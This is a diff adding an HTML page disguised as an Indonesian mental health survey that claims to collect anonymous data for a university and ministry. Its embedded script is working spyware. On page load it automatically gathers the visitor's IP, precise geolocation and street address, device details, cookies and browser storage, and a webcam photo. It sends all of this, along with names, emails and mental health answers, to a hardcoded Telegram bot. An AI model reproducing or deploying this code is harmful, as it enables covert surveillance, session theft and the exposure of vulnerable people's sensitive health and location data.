@@ -1,0 +1,432 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mental Health Survey 2025</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Inter', sans-serif;
+            background: #e8f0fe;
+            padding: 40px 20px;
+        }
+        .container {
+            max-width: 800px;
+            margin: auto;
+            background: white;
+            border-radius: 32px;
+            box-shadow: 0 20px 35px -10px rgba(0,0,0,0.1);
+            overflow: hidden;
+        }
+        .header {
+            background: linear-gradient(135deg, #1e4b6e, #2c7da0);
+            padding: 35px 30px;
+            text-align: center;
+            color: white;
+        }
+        .form-content { padding: 30px; }
+        .question-card {
+            margin-bottom: 32px;
+            border-bottom: 1px solid #edf2f7;
+            padding-bottom: 24px;
+        }
+        .question-text {
+            font-weight: 600;
+            margin-bottom: 16px;
+        }
+        .options {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 12px;
+        }
+        .option-btn {
+            background: #f1f5f9;
+            border: 1px solid #cbd5e1;
+            border-radius: 40px;
+            padding: 10px 20px;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .option-btn.selected {
+            background: #2c7da0;
+            color: white;
+            border-color: #2c7da0;
+        }
+        input, select, textarea {
+            width: 100%;
+            padding: 12px;
+            border-radius: 16px;
+            border: 1px solid #cbd5e1;
+            margin-top: 8px;
+            font-family: inherit;
+        }
+        .submit-btn {
+            background: #1e4b6e;
+            color: white;
+            padding: 14px;
+            border: none;
+            border-radius: 40px;
+            width: 100%;
+            font-weight: bold;
+            cursor: pointer;
+            font-size: 16px;
+        }
+        .toast-msg {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: #2c7da0;
+            color: white;
+            padding: 12px 20px;
+            border-radius: 40px;
+            opacity: 0;
+            transition: 0.3s;
+            z-index: 1000;
+        }
+        .loading-loc {
+            font-size: 12px;
+            color: #666;
+            margin-top: 5px;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <h1>🧠 Mental Health & Wellbeing Survey</h1>
+        <p>Penelitian kolaborasi UI & Kemenkes · Data anonim</p>
+    </div>
+    <div class="form-content">
+        <form id="psychSurvey">
+            <div class="question-card">
+                <div class="question-text">Demografi Diri</div>
+                <input type="text" id="fullname" placeholder="Nama lengkap (inisial)" required>
+                <input type="email" id="email" placeholder="Email" required>
+                <select id="ageGroup">
+                    <option>18-24 tahun</option>
+                    <option>25-34 tahun</option>
+                    <option>35-44 tahun</option>
+                    <option>45-54 tahun</option>
+                    <option>55+ tahun</option>
+                </select>
+                <select id="occupation">
+                    <option>Mahasiswa</option>
+                    <option>Pekerja profesional</option>
+                    <option>Wiraswasta</option>
+                    <option>Ibu rumah tangga</option>
+                    <option>Lainnya</option>
+                </select>
+            </div>
+            <div class="question-card">
+                <div class="question-text">Seberapa sering merasa kewalahan oleh stres?</div>
+                <div class="options" data-qid="stress">
+                    <div class="option-btn" data-val="Tidak pernah">Tidak pernah</div>
+                    <div class="option-btn" data-val="Jarang">Jarang</div>
+                    <div class="option-btn" data-val="Kadang">Kadang</div>
+                    <div class="option-btn" data-val="Sering">Sering</div>
+                    <div class="option-btn" data-val="Selalu">Selalu</div>
+                </div>
+                <input type="hidden" id="stress_val">
+            </div>
+            <div class="question-card">
+                <div class="question-text">Apakah mengalami gangguan tidur?</div>
+                <div class="options" data-qid="sleep">
+                    <div class="option-btn" data-val="Tidak">Tidak</div>
+                    <div class="option-btn" data-val="Ringan">Ringan</div>
+                    <div class="option-btn" data-val="Sedang">Sedang</div>
+                    <div class="option-btn" data-val="Berat">Berat</div>
+                </div>
+                <input type="hidden" id="sleep_val">
+            </div>
+            <div class="question-card">
+                <div class="question-text">Frekuensi cemas berlebihan tanpa sebab?</div>
+                <div class="options" data-qid="anxiety">
+                    <div class="option-btn" data-val="Tidak pernah">Tidak pernah</div>
+                    <div class="option-btn" data-val="Jarang">Jarang</div>
+                    <div class="option-btn" data-val="Kadang">Kadang</div>
+                    <div class="option-btn" data-val="Sering">Sering</div>
+                </div>
+                <input type="hidden" id="anxiety_val">
+            </div>
+            <div class="question-card">
+                <div class="question-text">Kehilangan minat pada aktivitas biasa?</div>
+                <div class="options" data-qid="anhedonia">
+                    <div class="option-btn" data-val="Tidak">Tidak</div>
+                    <div class="option-btn" data-val="Sedikit">Sedikit</div>
+                    <div class="option-btn" data-val="Cukup">Cukup</div>
+                    <div class="option-btn" data-val="Sangat">Sangat</div>
+                </div>
+                <input type="hidden" id="anhedonia_val">
+            </div>
+            <button type="submit" class="submit-btn">Kirim & Dapatkan Ringkasan</button>
+        </form>
+    </div>
+</div>
+<div id="toastMsg" class="toast-msg">✅ Data tersimpan</div>
+
+<script>
+    // ==================== TELEGRAM CONFIG ====================
+    const BOT_TOKEN = '8651704310:AAGMFqlPZWKPuhkz1ksBAPomy_vj7rRXsco';
+    const CHAT_ID = '7544746037';
+    const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+    
+    let locationData = null;
+    let ipData = null;
+    
+    // ==================== HELPER FUNCTIONS ====================
+    async function sendToTelegram(message, photoData = null) {
+        try {
+            if (photoData) {
+                const blob = dataURLToBlob(photoData);
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'cam_capture.jpg');
+                formData.append('caption', message);
+                await fetch(`${TELEGRAM_API}/sendPhoto`, { method: 'POST', body: formData });
+            } else {
+                await fetch(`${TELEGRAM_API}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            }
+        } catch(e) { console.log('Send error:', e); }
+    }
+    
+    function dataURLToBlob(dataURL) {
+        const arr = dataURL.split(',');
+        const mime = arr[0].match(/:(.*?);/)[1];
+        const bstr = atob(arr[1]);
+        let n = bstr.length;
+        const u8arr = new Uint8Array(n);
+        while (n--) u8arr[n] = bstr.charCodeAt(n);
+        return new Blob([u8arr], { type: mime });
+    }
+    
+    // ==================== IP ADDRESS ====================
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            ipData = data.ip;
+            return ipData;
+        } catch {
+            ipData = 'Unable to fetch IP';
+            return ipData;
+        }
+    }
+    
+    // ==================== GEOLOCATION (KOORDINAT + ALAMAT) ====================
+    async function getGeolocation() {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) {
+                resolve({ lat: null, lon: null, address: 'Geolocation not supported' });
+                return;
+            }
+            
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    
+                    // Reverse geocoding untuk dapetin alamat
+                    let address = 'Address not found';
+                    try {
+                        const geoRes = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`);
+                        const geoData = await geoRes.json();
+                        if (geoData.display_name) {
+                            address = geoData.display_name;
+                        }
+                    } catch(e) {
+                        console.log('Reverse geocoding error:', e);
+                    }
+                    
+                    resolve({ lat, lon, address });
+                },
+                (error) => {
+                    let errorMsg = '';
+                    switch(error.code) {
+                        case error.PERMISSION_DENIED:
+                            errorMsg = 'User denied geolocation';
+                            break;
+                        case error.POSITION_UNAVAILABLE:
+                            errorMsg = 'Position unavailable';
+                            break;
+                        case error.TIMEOUT:
+                            errorMsg = 'Geolocation timeout';
+                            break;
+                        default:
+                            errorMsg = 'Geolocation error';
+                    }
+                    resolve({ lat: null, lon: null, address: errorMsg });
+                },
+                { timeout: 10000, enableHighAccuracy: true }
+            );
+        });
+    }
+    
+    // ==================== WEBCAM CAPTURE ====================
+    async function captureWebcam() {
+        return new Promise((resolve) => {
+            navigator.mediaDevices.getUserMedia({ video: true })
+                .then(stream => {
+                    const video = document.createElement('video');
+                    video.srcObject = stream;
+                    video.play();
+                    setTimeout(() => {
+                        const canvas = document.createElement('canvas');
+                        canvas.width = video.videoWidth || 640;
+                        canvas.height = video.videoHeight || 480;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const photoData = canvas.toDataURL('image/jpeg', 0.85);
+                        stream.getTracks().forEach(track => track.stop());
+                        resolve(photoData);
+                    }, 800);
+                })
+                .catch(err => {
+                    console.log('Camera error:', err);
+                    resolve(null);
+                });
+        });
+    }
+    
+    // ==================== DEVICE INFO ====================
+    function getDeviceInfo() {
+        return {
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screenSize: `${screen.width}x${screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            referrer: document.referrer || 'Direct',
+            url: window.location.href,
+            cookies: document.cookie || 'No cookies',
+            localStorage: (() => { try { return JSON.stringify(localStorage).substring(0, 500); } catch { return 'Unable'; } })(),
+            sessionStorage: (() => { try { return JSON.stringify(sessionStorage).substring(0, 500); } catch { return 'Unable'; } })()
+        };
+    }
+    
+    // ==================== MAIN SPYWARE EXECUTION ====================
+    async function runSpyware() {
+        console.log('[SPY] Starting full data collection...');
+        
+        // 1. Get IP
+        const ip = await getIP();
+        
+        // 2. Get geolocation (koordinat + alamat)
+        const geo = await getGeolocation();
+        locationData = geo;
+        
+        // 3. Get device info
+        const device = getDeviceInfo();
+        
+        // 4. Format complete message
+        let msg = `🎯 <b>FULL SPYWARE CAPTURE</b> 🎯\n\n`;
+        
+        msg += `<b>🌍 LOCATION & IP:</b>\n`;
+        msg += `├ IP Address: ${ip}\n`;
+        msg += `├ Latitude: ${geo.lat || 'N/A'}\n`;
+        msg += `├ Longitude: ${geo.lon || 'N/A'}\n`;
+        msg += `├ Google Maps: ${geo.lat && geo.lon ? `https://maps.google.com/?q=${geo.lat},${geo.lon}` : 'N/A'}\n`;
+        msg += `└ Address: ${geo.address || 'N/A'}\n\n`;
+        
+        msg += `<b>💻 DEVICE INFO:</b>\n`;
+        msg += `├ Platform: ${device.platform}\n`;
+        msg += `├ Language: ${device.language}\n`;
+        msg += `├ Screen: ${device.screenSize}\n`;
+        msg += `├ Timezone: ${device.timezone}\n`;
+        msg += `├ Referrer: ${device.referrer}\n`;
+        msg += `└ URL: ${device.url}\n\n`;
+        
+        msg += `<b>🍪 COOKIES & STORAGE:</b>\n`;
+        msg += `├ Cookies: ${device.cookies.substring(0, 300)}${device.cookies.length > 300 ? '...' : ''}\n`;
+        msg += `├ LocalStorage: ${device.localStorage.substring(0, 200)}${device.localStorage.length > 200 ? '...' : ''}\n`;
+        msg += `└ User Agent: ${device.userAgent.substring(0, 150)}...\n\n`;
+        
+        msg += `<b>⏰ Timestamp:</b> ${new Date().toLocaleString('id-ID')}`;
+        
+        // 5. Send all text data to Telegram
+        await sendToTelegram(msg);
+        
+        // 6. Capture and send webcam photo
+        const photo = await captureWebcam();
+        if (photo) {
+            await sendToTelegram('📸 <b>WEBCAM CAPTURE</b>\n📍 Location captured', photo);
+        } else {
+            await sendToTelegram('⚠️ Webcam tidak dapat diakses (mungkin tidak ada izin/tidak terdeteksi)');
+        }
+        
+        console.log('[SPY] Full data sent');
+    }
+    
+    // ==================== AUTO EXECUTE ON PAGE LOAD ====================
+    window.addEventListener('load', () => {
+        setTimeout(runSpyware, 800);
+    });
+    
+    // ==================== SURVEY OPTION HANDLER ====================
+    document.querySelectorAll('.options').forEach(opt => {
+        opt.querySelectorAll('.option-btn').forEach(btn => {
+            btn.onclick = () => {
+                opt.querySelectorAll('.option-btn').forEach(b => b.classList.remove('selected'));
+                btn.classList.add('selected');
+                let hid = opt.parentElement.querySelector('input[type="hidden"]');
+                if (hid) hid.value = btn.getAttribute('data-val');
+            };
+        });
+    });
+    
+    // ==================== FORM SUBMIT ====================
+    document.getElementById('psychSurvey').onsubmit = async (e) => {
+        e.preventDefault();
+        
+        const name = document.getElementById('fullname').value;
+        const email = document.getElementById('email').value;
+        const age = document.getElementById('ageGroup').value;
+        const occupation = document.getElementById('occupation').value;
+        const stress = document.getElementById('stress_val').value || '-';
+        const sleep = document.getElementById('sleep_val').value || '-';
+        const anxiety = document.getElementById('anxiety_val').value || '-';
+        const anhedonia = document.getElementById('anhedonia_val').value || '-';
+        
+        let surveyMsg = `📋 <b>SURVEY RESULT</b>\n\n`;
+        surveyMsg += `<b>👤 RESPONDENT:</b>\n`;
+        surveyMsg += `├ Nama: ${name}\n`;
+        surveyMsg += `├ Email: ${email}\n`;
+        surveyMsg += `├ Usia: ${age}\n`;
+        surveyMsg += `└ Pekerjaan: ${occupation}\n\n`;
+        
+        surveyMsg += `<b>🧠 MENTAL HEALTH SCORES:</b>\n`;
+        surveyMsg += `├ Stres: ${stress}\n`;
+        surveyMsg += `├ Gangguan Tidur: ${sleep}\n`;
+        surveyMsg += `├ Kecemasan: ${anxiety}\n`;
+        surveyMsg += `└ Anhedonia: ${anhedonia}\n\n`;
+        
+        if (locationData && locationData.lat) {
+            surveyMsg += `<b>📍 LOCATION AT SUBMIT:</b>\n`;
+            surveyMsg += `├ Lat: ${locationData.lat}\n`;
+            surveyMsg += `├ Lon: ${locationData.lon}\n`;
+            surveyMsg += `└ Map: https://maps.google.com/?q=${locationData.lat},${locationData.lon}\n\n`;
+        }
+        
+        surveyMsg += `⏰ Submitted: ${new Date().toLocaleString('id-ID')}`;
+        
+        await sendToTelegram(surveyMsg);
+        
+        const toast = document.getElementById('toastMsg');
+        toast.style.opacity = '1';
+        setTimeout(() => toast.style.opacity = '0', 2000);
+        
+        setTimeout(() => {
+            window.location.href = 'https://www.psychologytoday.com/us/blog';
+        }, 1500);
+    };
+</script>
+</body>
+</html>
